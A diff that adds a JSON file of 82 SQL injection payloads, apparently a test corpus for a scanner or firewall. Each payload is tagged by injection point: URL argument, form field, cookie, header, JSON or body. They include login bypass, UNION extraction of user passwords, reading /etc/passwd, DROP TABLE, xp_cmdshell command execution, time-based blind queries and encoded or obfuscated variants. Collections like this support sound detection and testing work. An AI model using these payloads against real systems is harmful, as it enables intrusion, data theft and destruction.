@@ -1,0 +1,578 @@
+[
+ {
+  "id": "sqli-001",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' or '1'='1"
+ },
+ {
+  "id": "sqli-002",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' OR 1=1--"
+ },
+ {
+  "id": "sqli-003",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "' or 1=1#"
+ },
+ {
+  "id": "sqli-004",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "admin'--"
+ },
+ {
+  "id": "sqli-005",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "admin' #"
+ },
+ {
+  "id": "sqli-006",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1 or 1=1"
+ },
+ {
+  "id": "sqli-007",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1) or (1=1"
+ },
+ {
+  "id": "sqli-008",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' or '1'='1' /*"
+ },
+ {
+  "id": "sqli-009",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "' OR ''='"
+ },
+ {
+  "id": "sqli-010",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "\" or \"\"=\""
+ },
+ {
+  "id": "sqli-011",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' AND 1=1 --"
+ },
+ {
+  "id": "sqli-012",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' and '1'='2"
+ },
+ {
+  "id": "sqli-013",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "' or 'a'='a"
+ },
+ {
+  "id": "sqli-014",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "') or ('1'='1"
+ },
+ {
+  "id": "sqli-015",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "')) or (('1'='1"
+ },
+ {
+  "id": "sqli-016",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1 UNION SELECT NULL,NULL,NULL--"
+ },
+ {
+  "id": "sqli-017",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' UNION SELECT username,password FROM users--"
+ },
+ {
+  "id": "sqli-018",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "-1 union all select 1,2,version()"
+ },
+ {
+  "id": "sqli-019",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' UNION ALL SELECT NULL,table_name FROM information_schema.tables--"
+ },
+ {
+  "id": "sqli-020",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "0 union select 1,load_file('/etc/passwd'),3"
+ },
+ {
+  "id": "sqli-021",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1'; DROP TABLE users;--"
+ },
+ {
+  "id": "sqli-022",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1; DROP TABLE users"
+ },
+ {
+  "id": "sqli-023",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1'; INSERT INTO users VALUES('a','b');--"
+ },
+ {
+  "id": "sqli-024",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1;SELECT pg_sleep(5)--"
+ },
+ {
+  "id": "sqli-025",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' AND SLEEP(5)--"
+ },
+ {
+  "id": "sqli-026",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--"
+ },
+ {
+  "id": "sqli-027",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1 AND BENCHMARK(5000000,MD5(1))"
+ },
+ {
+  "id": "sqli-028",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1';WAITFOR DELAY '0:0:5'--"
+ },
+ {
+  "id": "sqli-029",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' AND 1=CONVERT(int,(SELECT @@version))--"
+ },
+ {
+  "id": "sqli-030",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' AND extractvalue(1,concat(0x7e,version()))--"
+ },
+ {
+  "id": "sqli-031",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' and updatexml(1,concat(0x7e,user()),1)--"
+ },
+ {
+  "id": "sqli-032",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>64--"
+ },
+ {
+  "id": "sqli-033",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1 and substring(@@version,1,1)=5"
+ },
+ {
+  "id": "sqli-034",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' ORDER BY 10--"
+ },
+ {
+  "id": "sqli-035",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1 order by 5#"
+ },
+ {
+  "id": "sqli-036",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' GROUP BY 1,2,3 HAVING 1=1--"
+ },
+ {
+  "id": "sqli-037",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "' HAVING 1=1--"
+ },
+ {
+  "id": "sqli-038",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "' or exists(select * from users)--"
+ },
+ {
+  "id": "sqli-039",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' and (select count(*) from users)>0--"
+ },
+ {
+  "id": "sqli-040",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "x' AND email IS NULL; --"
+ },
+ {
+  "id": "sqli-041",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' OR 'x'='x"
+ },
+ {
+  "id": "sqli-042",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "' or 1=1 limit 1 --"
+ },
+ {
+  "id": "sqli-043",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "admin' or '1'='1'--"
+ },
+ {
+  "id": "sqli-044",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "' union select null--"
+ },
+ {
+  "id": "sqli-045",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1/**/UNION/**/SELECT/**/1,2,3"
+ },
+ {
+  "id": "sqli-046",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1'/**/OR/**/1=1--"
+ },
+ {
+  "id": "sqli-047",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' oR '1'='1"
+ },
+ {
+  "id": "sqli-048",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' UnIoN SeLeCt 1,2--"
+ },
+ {
+  "id": "sqli-049",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "1%27%20or%20%271%27%3D%271"
+ },
+ {
+  "id": "sqli-050",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "1%20union%20select%201,2,3--%20"
+ },
+ {
+  "id": "sqli-051",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "%27%20or%201%3D1--"
+ },
+ {
+  "id": "sqli-052",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "1%27%3B%20DROP%20TABLE%20users%3B--"
+ },
+ {
+  "id": "sqli-053",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' or 1=1 into outfile '/tmp/x'--"
+ },
+ {
+  "id": "sqli-054",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1; EXEC xp_cmdshell('dir')--"
+ },
+ {
+  "id": "sqli-055",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1'; EXEC master..xp_cmdshell 'ping 10.0.0.1'--"
+ },
+ {
+  "id": "sqli-056",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' and 1=(select 1 from (select count(*),concat(version(),floor(rand(0)*2))x from information_schema.tables group by x)a)--"
+ },
+ {
+  "id": "sqli-057",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "' OR '1'='1' LIMIT 1 OFFSET 0 --"
+ },
+ {
+  "id": "sqli-058",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' || (select 1 from dual) || '"
+ },
+ {
+  "id": "sqli-059",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1'||'1'='1"
+ },
+ {
+  "id": "sqli-060",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "' or 0=0 --"
+ },
+ {
+  "id": "sqli-061",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "\" or 0=0 --"
+ },
+ {
+  "id": "sqli-062",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "') or '1'='1'--"
+ },
+ {
+  "id": "sqli-063",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' AND '1'=(SELECT '1')--"
+ },
+ {
+  "id": "sqli-064",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' RLIKE (SELECT (CASE WHEN (1=1) THEN 1 ELSE 0x28 END))--"
+ },
+ {
+  "id": "sqli-065",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' and ord(mid(version(),1,1))>51--"
+ },
+ {
+  "id": "sqli-066",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "john'; UPDATE users SET admin=1 WHERE name='john"
+ },
+ {
+  "id": "sqli-067",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "1' or id like '%"
+ },
+ {
+  "id": "sqli-068",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' OR 1=1 /*!50000 union*/ select 1--"
+ },
+ {
+  "id": "sqli-069",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "999999.9 union select 1,2"
+ },
+ {
+  "id": "sqli-070",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' AND (SELECT 1 FROM pg_sleep(3))--"
+ },
+ {
+  "id": "sqli-071",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1');select pg_sleep(3);--"
+ },
+ {
+  "id": "sqli-072",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1 or sleep(3)"
+ },
+ {
+  "id": "sqli-073",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "'; shutdown --"
+ },
+ {
+  "id": "sqli-074",
+  "module": "sqli",
+  "kind": "arg",
+  "name": "id",
+  "value": "1' or 1 in (select @@version)--"
+ },
+ {
+  "id": "sqli-075",
+  "module": "sqli",
+  "kind": "form",
+  "name": "name",
+  "value": "x' OR '1'='1"
+ },
+ {
+  "id": "sqli-076",
+  "module": "sqli",
+  "kind": "form",
+  "name": "search",
+  "value": "' UNION SELECT 1,2,3-- "
+ },
+ {
+  "id": "sqli-077",
+  "module": "sqli",
+  "kind": "cookie",
+  "name": "uid",
+  "value": "1' or '1'='1"
+ },
+ {
+  "id": "sqli-078",
+  "module": "sqli",
+  "kind": "header",
+  "name": "user-agent",
+  "value": "' or 1=1--"
+ },
+ {
+  "id": "sqli-079",
+  "module": "sqli",
+  "kind": "header",
+  "name": "referer",
+  "value": "http://a.example/?id=1' union select 1,2--"
+ },
+ {
+  "id": "sqli-080",
+  "module": "sqli",
+  "kind": "json",
+  "value": "{\"user\":\"admin' or '1'='1\",\"pass\":\"x\"}"
+ },
+ {
+  "id": "sqli-081",
+  "module": "sqli",
+  "kind": "json",
+  "value": "{\"filter\":{\"id\":\"1 union select 1,2,3\"}}"
+ },
+ {
+  "id": "sqli-082",
+  "module": "sqli",
+  "kind": "body",
+  "value": "id=1' or '1'='1"
+ }
+]
